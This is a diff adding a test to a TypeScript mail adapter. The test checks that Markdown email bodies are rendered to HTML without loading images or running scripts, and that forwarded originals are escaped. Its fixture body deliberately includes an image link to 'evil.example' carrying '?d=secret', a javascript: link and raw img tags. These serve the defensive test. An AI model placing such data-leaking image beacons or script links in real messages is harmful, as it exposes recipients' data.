@@ -1,5 +1,6 @@
 // The mail connection against an in-memory account: the folder allowlist is the boundary, checked in the adapter on every call.
 import { expect, test } from "bun:test";
+import PostalMime from "postal-mime";
 import { mail } from "../src/adapters/mail/index.ts";
 import { calendar } from "../src/adapters/calendar/index.ts";
 import { mcp } from "../src/adapters/mcp/index.ts";
@@ -182,6 +183,28 @@ test("draft and deliver_to_self only add a message: Drafts and the Inbox stay un
 
   expect((await a.port.call(t, "search", { mailbox: "Drafts" }, none)).ok).toBe(false);
   expect((await a.port.call(t, "read", { id: `${a.boxes.get("INBOX")![0]!.uid}@INBOX` }, none)).ok).toBe(false);
+});
+
+test("a body is formatted from Markdown, loads nothing and runs nothing, and a forwarded original is never read as Markdown", async () => {
+  const a = await account();
+  const t = target(["Cortex"]);
+  const html = async (raw: Uint8Array) => (await PostalMime.parse(raw)).html ?? "";
+  const body = "**Done:** see [notes](https://example.com/n)\nBest,\nMe\n\n![x](https://evil.example/?d=secret) [y](javascript:alert(1)) <img src=https://evil.example/p> Vec<String>\n\n- [x] done";
+  await a.port.call(t, "deliver_to_self", { subject: "Digest", body }, none);
+  const raw = a.boxes.get("INBOX")![0]!.raw;
+  const own = await html(raw);
+  expect((await parse(raw)).text).toBe(body);
+  expect(own).toContain("<strong>Done:</strong>");
+  expect(own).toContain('<a href="https://example.com/n">notes</a><br');
+  expect(own).toContain("Vec&lt;String&gt;");
+  expect(own).toContain("[x] done");
+  expect(own).not.toMatch(/<img|<script|href="javascript/i);
+
+  const original = await a.put("Cortex", "ann@example.com", "Hi", "**not bold** <img src=https://evil.example/q>");
+  await a.port.call(t, "send", { to: "bob@example.com", subject: "Fwd", body: "_See_ below.", forward: original }, none);
+  const fwd = await html(a.sent[0]!.raw);
+  expect(fwd).toContain("<em>See</em>");
+  expect(fwd).toContain("**not bold** &lt;img");
 });
 
 test("send goes out over SMTP at the checked address; a reply keeps the thread and a forward quotes the original", async () => {
